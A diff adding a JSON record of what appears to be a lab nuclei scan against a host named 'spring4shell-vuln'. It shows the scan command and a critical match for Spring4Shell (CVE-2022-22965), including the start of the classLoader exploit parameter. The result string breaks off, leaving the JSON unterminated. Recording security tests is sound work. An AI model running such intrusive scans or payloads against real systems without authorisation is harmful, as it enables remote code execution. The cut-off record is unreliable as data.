@@ -1,0 +1,14 @@
+{
+  "technique": "nuclei",
+  "target": "spring4shell-vuln",
+  "command": [
+    "nuclei",
+    "-u",
+    "http://spring4shell-vuln:8080",
+    "-jsonl",
+    "-o",
+    "/root/output/nuclei_spring4shell-vuln.jsonl",
+    "-silent"
+  ],
+  "result": "{\"template\":\"http/cves/2022/CVE-2022-22965.yaml\",\"template-url\":\"https://cloud.projectdiscovery.io/public/CVE-2022-22965\",\"template-id\":\"CVE-2022-22965\",\"template-path\":\"/root/nuclei-templates/http/cves/2022/CVE-2022-22965.yaml\",\"info\":{\"name\":\"Spring - Remote Code Execution\",\"author\":[\"justmumu\",\"arall\",\"dhiyaneshdk\",\"akincibor\"],\"tags\":[\"cve2022\",\"cve\",\"rce\",\"spring\",\"injection\",\"oast\",\"intrusive\",\"kev\",\"vmware\",\"vkev\",\"vuln\"],\"description\":\"Spring MVC and Spring WebFlux applications running on Java Development Kit 9+ are susceptible to remote code execution via data binding. It requires the application to run on Tomcat as a WAR deployment. An attacker can execute malware, obtain sensitive information, modify data, and/or gain full control over a compromised system without entering necessary credentials.\\n\",\"impact\":\"Successful exploitation of this vulnerability could allow an attacker to execute arbitrary code on the affected system.\\n\",\"reference\":[\"https://tanzu.vmware.com/security/cve-2022-22965\",\"https://www.lunasec.io/docs/blog/spring-rce-vulnerabilities/\",\"https://twitter.com/RandoriAttack/status/1509298490106593283\",\"https://mp.weixin.qq.com/s/kgw-O4Hsd9r2vfme3Y2Ynw\",\"https://twitter.com/_0xf4n9x_/status/1509935429365100546\",\"https://nvd.nist.gov/vuln/detail/cve-2022-22965\"],\"severity\":\"critical\",\"metadata\":{\"max-request\":4,\"product\":\"spring_framework\",\"vendor\":\"vmware\"},\"classification\":{\"cve-id\":[\"cve-2022-22965\"],\"cwe-id\":[\"cwe-94\"],\"cvss-metrics\":\"CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H\",\"cvss-score\":9.8,\"epss-score\":0.99638,\"epss-percentile\":0.99948,\"cpe\":\"cpe:2.3:a:vmware:spring_framework:*:*:*:*:*:*:*:*\"},\"remediation\":\"If the application is deployed as a Spring Boot executable jar, i.e. the default, it is not vulnerable to this exploit.\"},\"type\":\"http\",\"host\":\"spring4shell-vuln\",\"port\":\"8080\",\"scheme\":\"http\",\"url\":\"http://spring4shell-vuln:8080\",\"matched-at\":\"http://spring4shell-vuln:8080/?class.module.classLoader.resources.context.configFile="
+}
